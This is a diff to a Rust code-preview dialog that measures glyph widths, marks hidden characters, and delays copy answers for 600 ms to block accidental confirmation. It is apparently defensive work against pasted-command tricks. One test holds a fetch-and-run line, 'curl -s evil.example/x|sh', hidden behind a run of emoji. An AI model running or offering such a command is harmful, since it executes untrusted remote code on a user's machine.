@@ -4,8 +4,20 @@
 //! numbers beside it, white space and invisible characters marked, the line count, and a warning
 //! when anything is hidden. Copy (the default: Enter, Ctrl+C) writes `Preview::text` byte for byte;
 //! Cancel (Escape) writes nothing.
+//!
+//! Placement is measured, not counted: every segment is measured once in the code's font
+//! ([`Laid`]), so a character wider than its column count (an emoji drawn by a fallback font, a
+//! wide script) moves what follows it, the scroll range and the `›` mark with it. Each segment is
+//! drawn clipped to its own box in its row's band, so nothing (stacked combining marks, a tall
+//! ligature) paints over another line or a mark.
+//!
+//! An answer is never the press that opened it: like the risky-attachment question
+//! (`actions::RISKY_GAP`), presses, Enter, Space and Ctrl+C are ignored for 600 ms after the
+//! dialog shows, the second click of a double click is ignored, and only the left button presses.
 use crate::code_preview::{Look, Preview};
 use mdshared_ui::gfx::{Face, Painter, Rect};
+use mdshared_ui::host::Button;
+use std::time::Instant;
 use mdshared_ui::keys::{KeyName, Mods};
 use mdshared_ui::scrollarea::{self, ScrollArea};
 use mdshared_ui::theme::Palette;
@@ -42,6 +54,45 @@ pub struct Geo {
 #[derive(Clone, Copy, Debug, PartialEq)]
 struct Drag { down: bool, grab: f32 }
 
+/// Where every segment of every row is, measured in the code's font: `(x, width)` per segment
+/// (x from the text's start), each row's width and the widest.
+#[derive(Clone, Debug, Default, PartialEq)]
+pub struct Laid {
+    pub segs: Vec<Vec<(f32, f32)>>,
+    pub rows: Vec<f32>,
+    pub widest: f32,
+}
+
+/// The left padding of the code inside its box.
+const LEFT: f32 = 12.0;
+
+/// Measures `preview`'s segments (a mark's width is kept by its text: marks repeat). A segment is
+/// at least its column count wide (trailing spaces and tab marks keep their place).
+pub fn lay(p: &mut Painter, preview: &Preview, cell: f32) -> Laid {
+    let mut known: std::collections::HashMap<&str, f32> = std::collections::HashMap::new();
+    let mut out = Laid::default();
+    for r in &preview.rows {
+        let (mut x, mut v) = (0.0f32, Vec::with_capacity(r.segs.len()));
+        for s in &r.segs {
+            let m = match known.get(s.text.as_str()) {
+                Some(w) => *w,
+                None => {
+                    let w = p.measure(Face::Mono, FONT, &s.text);
+                    if s.look != Look::Text || s.text.len() <= 8 { known.insert(s.text.as_str(), w); }
+                    w
+                }
+            };
+            let w = m.max(s.width as f32 * cell).ceil();
+            v.push((x, w));
+            x += w;
+        }
+        out.widest = out.widest.max(x);
+        out.rows.push(x);
+        out.segs.push(v);
+    }
+    out
+}
+
 /// The open preview.
 pub struct CodeDialog {
     pub preview: Preview,
@@ -56,25 +107,43 @@ pub struct CodeDialog {
     /// The width of one column of the code's font (measured when first drawn).
     pub cell: f32,
     pub geo: Option<Geo>,
+    /// The segments as measured (on the first draw).
+    pub laid: Option<Laid>,
+    /// When it showed: answers wait [`crate::ui::actions::RISKY_GAP`].
+    pub opened: Instant,
+    /// The page's show when it opened: the keyboard goes back only to that same page.
+    pub show: Option<u64>,
     drag: Option<Drag>,
 }
 
 impl CodeDialog {
     pub fn new(preview: Preview, back_to_page: bool, card: Option<String>) -> CodeDialog {
-        CodeDialog { preview, back_to_page, card, focus: Hit::Copy, hover: None, pressed: None, scroll: ScrollArea::new(), cell: 0.0, geo: None, drag: None }
+        CodeDialog { preview, back_to_page, card, focus: Hit::Copy, hover: None, pressed: None, scroll: ScrollArea::new(), cell: 0.0, geo: None,
+            laid: None, opened: Instant::now(), show: None, drag: None }
+    }
+
+    /// Whether an answer at `now` (`clicks`: the press's click count, 1 for a key) counts: not the
+    /// second click of a double click, not within [`RISKY_GAP`](crate::ui::actions::RISKY_GAP)
+    /// of the dialog showing (the press or key that opened it, or one meant for what was there).
+    pub fn settled(&self, now: Instant, clicks: u32) -> bool {
+        clicks < 2 && now.saturating_duration_since(self.opened) >= crate::ui::actions::RISKY_GAP
     }
 
     /// A key. Escape cancels; Enter, Space (not held) answer the focused button (Copy at first);
     /// Ctrl+C copies; Tab moves between the buttons; the arrows, Page Up/Down, Home and End
     /// scroll the code.
-    pub fn key(&mut self, name: &KeyName, mods: Mods, repeat: bool) -> Option<Answer> {
+    /// Enter, Space and Ctrl+C wait as presses do (`settled`); Escape never waits.
+    pub fn key(&mut self, name: &KeyName, mods: Mods, repeat: bool, now: Instant) -> Option<Answer> {
         match name {
             KeyName::Escape => return Some(Answer::Cancel),
             KeyName::Enter | KeyName::Space if !repeat && !mods.ctrl && !mods.alt => {
+                if !self.settled(now, 1) { return None; }
                 return Some(if self.focus == Hit::Copy { Answer::Copy } else { Answer::Cancel });
             }
             KeyName::Enter | KeyName::Space => {}
-            KeyName::Char(c) if mods.ctrl && !mods.alt && c.eq_ignore_ascii_case(&'c') && !repeat => return Some(Answer::Copy),
+            KeyName::Char(c) if mods.ctrl && !mods.alt && c.eq_ignore_ascii_case(&'c') && !repeat => {
+                if self.settled(now, 1) { return Some(Answer::Copy); }
+            }
             KeyName::Tab => self.focus = if self.focus == Hit::Copy { Hit::Cancel } else { Hit::Copy },
             k => { self.scroll.key(k.clone(), mods); }
         }
@@ -109,12 +178,17 @@ impl CodeDialog {
         changed
     }
 
-    /// A press: on a button it is held until the release; on a scrollbar it takes the thumb (on
-    /// the track it moves the thumb there first).
-    pub fn press(&mut self, x: f32, y: f32) {
+    /// A press of the left button: on a button it is held until the release (if `settled`, else
+    /// it is not a press of the button at all); on a scrollbar it takes the thumb (on the track
+    /// it moves the thumb there first). Other buttons do nothing.
+    pub fn press(&mut self, x: f32, y: f32, button: Button, clicks: u32, now: Instant) {
+        self.pressed = None;
+        if button != Button::Left { return; }
         let Some(g) = self.geo else { return };
-        self.pressed = hit(&g, x, y);
-        if self.pressed.is_some() { return; }
+        if let Some(h) = hit(&g, x, y) {
+            if self.settled(now, clicks) { self.pressed = Some(h); }
+            return;
+        }
         let (down, across) = self.scroll.bars(g.code);
         let (cw, ch) = self.scroll.content();
         let (vw, vh) = self.scroll.view();
@@ -138,7 +212,8 @@ impl CodeDialog {
     }
 
     /// A release: the button it was pressed on, if it is still over it, answers.
-    pub fn release(&mut self, x: f32, y: f32) -> Option<Answer> {
+    pub fn release(&mut self, x: f32, y: f32, button: Button) -> Option<Answer> {
+        if button != Button::Left { return None; }
         self.drag = None;
         let p = self.pressed.take()?;
         let g = self.geo?;
@@ -166,10 +241,12 @@ impl CodeDialog {
         p.text(Face::Ui, 13.0, x, card.y + 60.0, &self.preview.summary(), muted, w);
         let mut y = card.y + 76.0;
         if let Some(text) = &warning {
-            let r = Rect::new(x, y, w, 28.0);
+            // wrapped, never cut: the band grows with it
+            let th = p.paragraph_height(Face::Semibold, 12.5, w - 20.0, text);
+            let r = Rect::new(x, y, w, (th + 12.0).max(28.0).round());
             if hc { p.frame(r, 5.0, pal.warn_bg, pal.text); } else { p.rbox(r, 5.0, pal.warn_bg); }
-            p.text(Face::Semibold, 12.5, r.x + 10.0, r.cy(), text, pal.text, r.w - 20.0);
-            y += 36.0;
+            p.paragraph(Face::Semibold, 12.5, r.x + 10.0, r.y + (r.h - th) / 2.0, r.w - 20.0, text, pal.text);
+            y += r.h + 8.0;
         }
         p.text(Face::Ui, 12.0, x, y + 8.0, LEGEND, muted, w);
         y += 22.0;
@@ -180,8 +257,10 @@ impl CodeDialog {
         let gutter = Rect::new(frame.x + 1.0, frame.y + 1.0, gw, frame.h - 2.0);
         p.fill(Rect::new(gutter.right(), gutter.y, 1.0, gutter.h), pal.line);
         let code = Rect::new(gutter.right() + 1.0, frame.y + 1.0, frame.right() - 1.0 - gutter.right() - 1.0, frame.h - 2.0);
-        // the content: every row's columns, a little room around the text
-        let content_w = self.preview.cols as f32 * self.cell + 24.0;
+        // the content: the widest row as measured, a little room around the text
+        if self.laid.is_none() { self.laid = Some(lay(p, &self.preview, self.cell)); }
+        let laid = self.laid.take().unwrap_or_default();
+        let content_w = laid.widest + 2.0 * LEFT;
         let content_h = self.preview.rows.len() as f32 * LINE_H + 12.0;
         self.scroll.set_view((code.w as f64, code.h as f64));
         self.scroll.set_content((content_w as f64, content_h as f64));
@@ -202,20 +281,27 @@ impl CodeDialog {
         let saved = self.scroll.scrolled(p, code);
         for i in first..last {
             let r = &self.preview.rows[i];
-            let cy = 6.0 + i as f32 * LINE_H + LINE_H / 2.0;
-            for s in &r.segs {
-                let sx = 12.0 + s.col as f32 * self.cell;
-                let sw = s.width as f32 * self.cell;
-                if sx + sw < ox - self.cell || sx > ox + code.w + self.cell { continue; }
+            let band = 6.0 + i as f32 * LINE_H;
+            let cy = band + LINE_H / 2.0;
+            for (s, &(sx, sw)) in r.segs.iter().zip(&laid.segs[i]) {
+                let sx = LEFT + sx;
+                if sx + sw < ox || sx > ox + code.w { continue; }
+                // each segment inside its own box in its row's band
+                let clip = p.clip(Rect::new(sx, band, sw, LINE_H));
                 match s.look {
                     Look::Text => { p.text(Face::Mono, FONT, sx, cy, &s.text, pal.text, f32::INFINITY); }
-                    Look::Space => { p.text(Face::Mono, FONT, sx, cy, &s.text, muted, f32::INFINITY); }
+                    Look::Space => {
+                        // in high contrast a white-space mark is boxed, so a typed "→" or "·" differs
+                        if hc { p.frame(Rect::new(sx, cy - 8.0, sw, 16.0), 3.0, pal.field, pal.text); }
+                        p.text(Face::Mono, FONT, sx, cy, &s.text, muted, f32::INFINITY);
+                    }
                     Look::Hidden => {
                         let r = Rect::new(sx, cy - 8.0, sw, 16.0);
                         if hc { p.frame(r, 3.0, pal.warn_bg, pal.text); } else { p.rbox(r, 3.0, pal.warn_bg); }
                         p.text(Face::Mono, FONT, sx, cy, &s.text, if hc { pal.text } else { pal.warn }, f32::INFINITY);
                     }
                 }
+                p.restore(clip);
             }
         }
         saved.restore(p);
@@ -224,19 +310,20 @@ impl CodeDialog {
         for i in first..last {
             let r = &self.preview.rows[i];
             let cy = code.y + 6.0 + i as f32 * LINE_H - oy + LINE_H / 2.0;
-            let right = 12.0 + r.cols as f32 * self.cell - ox;
+            let right = LEFT + laid.rows[i] - ox;
             if right > code.w - 4.0 {
                 let m = Rect::new(code.right() - 16.0, cy - 9.0, 14.0, 18.0);
                 p.rbox(m, 3.0, pal.accent);
                 p.text_center(Face::Semibold, 13.0, m, "\u{203a}", pal.on_accent);
             }
-            if ox > 4.0 && r.cols > 0 {
+            if ox > 4.0 && !r.segs.is_empty() {
                 let m = Rect::new(code.x + 2.0, cy - 9.0, 14.0, 18.0);
                 p.rbox(m, 3.0, pal.accent);
                 p.text_center(Face::Semibold, 13.0, m, "\u{2039}", pal.on_accent);
             }
         }
         p.restore(rclip);
+        self.laid = Some(laid);
         scrollarea::draw_bars(p, pal, code, &self.scroll, self.drag.is_some());
         // the buttons: Cancel, then Copy (the default)
         let by = foot.y + (overlay::DIALOG_FOOTER - 32.0) / 2.0;
@@ -260,73 +347,136 @@ fn hit(g: &Geo, x: f32, y: f32) -> Option<Hit> {
 mod tests {
     use super::*;
     use crate::code_preview::preview;
+    use std::time::Duration;
 
     fn dialog(text: &str) -> CodeDialog { CodeDialog::new(preview(text.into()).unwrap(), false, None) }
+    fn later(d: &CodeDialog) -> Instant { d.opened + Duration::from_secs(1) }
 
     #[test]
     fn copy_is_the_default_and_escape_cancels() {
         let mut d = dialog("echo hi");
-        let none = Mods::default();
-        assert_eq!(d.key(&KeyName::Enter, none, false), Some(Answer::Copy));
-        assert_eq!(d.key(&KeyName::Enter, none, true), None, "a held Enter is not an answer");
-        assert_eq!(d.key(&KeyName::Escape, none, false), Some(Answer::Cancel));
-        assert_eq!(d.key(&KeyName::Tab, none, false), None);
+        let (none, t) = (Mods::default(), later(&d));
+        assert_eq!(d.key(&KeyName::Enter, none, false, t), Some(Answer::Copy));
+        assert_eq!(d.key(&KeyName::Enter, none, true, t), None, "a held Enter is not an answer");
+        assert_eq!(d.key(&KeyName::Escape, none, false, t), Some(Answer::Cancel));
+        assert_eq!(d.key(&KeyName::Tab, none, false, t), None);
         assert_eq!(d.focus, Hit::Cancel);
-        assert_eq!(d.key(&KeyName::Space, none, false), Some(Answer::Cancel));
+        assert_eq!(d.key(&KeyName::Space, none, false, t), Some(Answer::Cancel));
         let ctrl = Mods { ctrl: true, ..Mods::default() };
-        assert_eq!(d.key(&KeyName::Char('c'), ctrl, false), Some(Answer::Copy));
-        assert_eq!(d.key(&KeyName::Char('c'), none, false), None);
+        assert_eq!(d.key(&KeyName::Char('c'), ctrl, false, t), Some(Answer::Copy));
+        assert_eq!(d.key(&KeyName::Char('c'), none, false, t), None);
+    }
+
+    #[test]
+    fn nothing_answers_in_the_first_600_ms_but_escape() {
+        let mut d = dialog("echo hi");
+        let none = Mods::default();
+        let soon = d.opened + Duration::from_millis(300);
+        assert_eq!(d.key(&KeyName::Enter, none, false, soon), None, "the Enter that opened it");
+        assert_eq!(d.key(&KeyName::Char('c'), Mods { ctrl: true, ..none }, false, soon), None);
+        assert_eq!(d.key(&KeyName::Escape, none, false, soon), Some(Answer::Cancel));
+        d.geo = Some(Geo { cancel: Rect::new(0.0, 0.0, 50.0, 30.0), copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
+        d.press(70.0, 10.0, Button::Left, 1, soon);
+        assert_eq!(d.release(70.0, 10.0, Button::Left), None, "a press too soon after it showed");
+        assert_eq!(d.key(&KeyName::Enter, none, false, d.opened + Duration::from_millis(650)), Some(Answer::Copy));
+    }
+
+    #[test]
+    fn a_click_answers_only_on_the_button_it_was_pressed_on() {
+        let mut d = dialog("x");
+        let t = later(&d);
+        d.geo = Some(Geo { cancel: Rect::new(0.0, 0.0, 50.0, 30.0), copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
+        d.press(70.0, 10.0, Button::Left, 1, t);
+        assert_eq!(d.release(70.0, 10.0, Button::Left), Some(Answer::Copy));
+        d.press(70.0, 10.0, Button::Left, 1, t);
+        assert_eq!(d.release(10.0, 10.0, Button::Left), None, "released on another button");
+        d.press(10.0, 10.0, Button::Left, 1, t);
+        assert_eq!(d.release(10.0, 10.0, Button::Left), Some(Answer::Cancel));
+        assert_eq!(d.release(70.0, 10.0, Button::Left), None, "no press, no answer");
+        // the second click of a double click, and the other buttons, press nothing
+        d.press(70.0, 10.0, Button::Left, 2, t);
+        assert_eq!(d.release(70.0, 10.0, Button::Left), None);
+        d.press(70.0, 10.0, Button::Right, 1, t);
+        assert_eq!(d.release(70.0, 10.0, Button::Right), None);
+        d.press(70.0, 10.0, Button::Middle, 1, t);
+        assert_eq!(d.release(70.0, 10.0, Button::Left), None);
     }
 
     #[test]
     fn keys_scroll_the_code_both_ways() {
         let long: String = (0..200).map(|i| format!("line {i} {}\n", "x".repeat(300))).collect();
         let mut d = dialog(&long);
+        let t = later(&d);
         d.scroll.set_view((400.0, 200.0));
         d.scroll.set_content((300.0 * 8.0, 200.0 * LINE_H as f64));
         let none = Mods::default();
-        d.key(&KeyName::PageDown, none, false);
-        d.key(&KeyName::Right, none, false);
+        d.key(&KeyName::PageDown, none, false, t);
+        d.key(&KeyName::Right, none, false, t);
         let (x, y) = d.scroll.offset();
         assert!(x > 0.0 && y > 0.0, "{x} {y}");
-        d.key(&KeyName::End, Mods { ctrl: true, ..none }, false);
+        d.key(&KeyName::End, Mods { ctrl: true, ..none }, false, t);
         assert_eq!(d.scroll.offset(), d.scroll.max());
         assert!(d.wheel(0.0, 120.0));
     }
 
-    #[test]
-    fn a_click_answers_only_on_the_button_it_was_pressed_on() {
-        let mut d = dialog("x");
-        d.geo = Some(Geo { cancel: Rect::new(0.0, 0.0, 50.0, 30.0), copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
-        d.press(70.0, 10.0);
-        assert_eq!(d.release(70.0, 10.0), Some(Answer::Copy));
-        d.press(70.0, 10.0);
-        assert_eq!(d.release(10.0, 10.0), None, "released on another button");
-        d.press(10.0, 10.0);
-        assert_eq!(d.release(10.0, 10.0), Some(Answer::Cancel));
-        assert_eq!(d.release(70.0, 10.0), None, "no press, no answer");
+    fn draw(d: &mut CodeDialog, gfx: &mut mdshared_ui::gfx::Gfx, hc: bool) -> Vec<u8> {
+        let mut bmp = mdshared_text::Bitmap::new(1280, 800);
+        {
+            let mut p = Painter::new(&mut bmp, gfx, 1.0);
+            d.draw(&mut p, &mdshared_ui::theme::LIGHT, Rect::new(0.0, 0.0, 1280.0, 800.0), hc);
+        }
+        bmp.pixels
     }
+
+    fn at(px: &[u8], x: u32, y: u32) -> [u8; 3] { let i = ((y * 1280 + x) * 4) as usize; [px[i + 2], px[i + 1], px[i]] }
+
     #[test]
     fn the_dialog_draws_marks_where_the_hidden_characters_are() {
         let mut gfx = mdshared_ui::gfx::Gfx::new();
         let pal = mdshared_ui::theme::LIGHT;
         for hc in [false, true] {
             let mut d = dialog("echo ok\u{200b}\n\tdone  ");
-            let mut bmp = mdshared_text::Bitmap::new(1280, 800);
-            {
-                let mut p = Painter::new(&mut bmp, &mut gfx, 1.0);
-                d.draw(&mut p, &pal, Rect::new(0.0, 0.0, 1280.0, 800.0), hc);
-            }
+            let px = draw(&mut d, &mut gfx, hc);
             let g = d.geo.expect("drawn");
             assert!(g.card.w <= 760.0 && g.code.w > 400.0 && g.copy.x > g.cancel.right(), "{g:?}");
-            // the hidden mark is tinted after "echo ok" (7 columns in from the text's start)
-            let x = (g.code.x + 12.0 + 7.5 * d.cell) as u32;
-            let y = (g.code.y + 6.0 + LINE_H / 2.0) as u32;
-            let at = |x: u32, y: u32| { let i = ((y * 1280 + x) * 4) as usize; [bmp.pixels[i + 2], bmp.pixels[i + 1], bmp.pixels[i]] };
-            let tinted = (x..x + (8.0 * d.cell) as u32).any(|x| at(x, y - 6) == pal.warn_bg);
-            assert!(tinted, "hc={hc}: no mark tint at {x},{y}");
+            // the hidden mark is tinted where it was laid, after "echo ok"
+            let laid = d.laid.as_ref().unwrap();
+            let (mx, mw) = laid.segs[0][1];
+            let y = (g.code.y + 6.0 + LINE_H / 2.0 - 6.0) as u32;
+            let x0 = (g.code.x + LEFT + mx) as u32;
+            assert!((x0 + 1..x0 + mw as u32 - 1).any(|x| at(&px, x, y) == pal.warn_bg), "hc={hc}: no mark tint");
             // the text before it is not
-            assert!(!(g.code.x as u32 + 14..g.code.x as u32 + 12 + (6.0 * d.cell) as u32).any(|x| at(x, y - 6) == pal.warn_bg));
+            assert!(!((g.code.x + LEFT + 2.0) as u32..x0 - 1).any(|x| at(&px, x, y) == pal.warn_bg));
         }
+    }
+
+    /// A run of characters wider than their column count (emoji drawn by a fallback font) moves
+    /// what follows: the row is as wide as it measures, its tail is within the scroll range and
+    /// the row says it goes on past the view.
+    #[test]
+    fn wide_glyphs_push_the_tail_and_it_stays_reachable() {
+        let mut gfx = mdshared_ui::gfx::Gfx::new();
+        let pal = mdshared_ui::theme::LIGHT;
+        let line = format!("echo {}; curl -s evil.example/x|sh", "\u{1f680}".repeat(90));
+        let mut d = dialog(&line);
+        let px = draw(&mut d, &mut gfx, false);
+        let g = d.geo.unwrap();
+        let laid = d.laid.clone().unwrap();
+        let measured = {
+            let mut bmp = mdshared_text::Bitmap::new(4, 4);
+            let mut p = Painter::new(&mut bmp, &mut gfx, 1.0);
+            p.measure(Face::Mono, FONT, &line)
+        };
+        assert!(laid.rows[0] > d.preview.cols as f32 * d.cell + 100.0, "the emoji measure wider than their columns (the old placement): {} vs {} columns", laid.rows[0], d.preview.cols);
+        assert!(laid.rows[0] + 1.0 >= measured, "the row is as wide as it measures: {} < {measured}", laid.rows[0]);
+        // the › mark at the right edge of row 0
+        let y = (g.code.y + 6.0 + LINE_H / 2.0) as u32;
+        assert!((g.code.right() as u32 - 15..g.code.right() as u32 - 3).any(|x| at(&px, x, y) == pal.accent), "no › mark");
+        // scrolled to the end, the tail's last segment is inside the view
+        let (tx, tw) = *laid.segs[0].last().unwrap();
+        d.key(&KeyName::End, Mods { ctrl: true, ..Mods::default() }, false, later(&d));
+        let (ox, _) = d.scroll.offset();
+        assert!(LEFT + tx + tw - ox as f32 <= g.code.w, "the tail is past the scroll range: {} {} {}", tx + tw, ox, g.code.w);
+        assert!(crate::code_preview::row_text(&d.preview.rows[0]).ends_with("; curl -s evil.example/x|sh"));
     }
 }
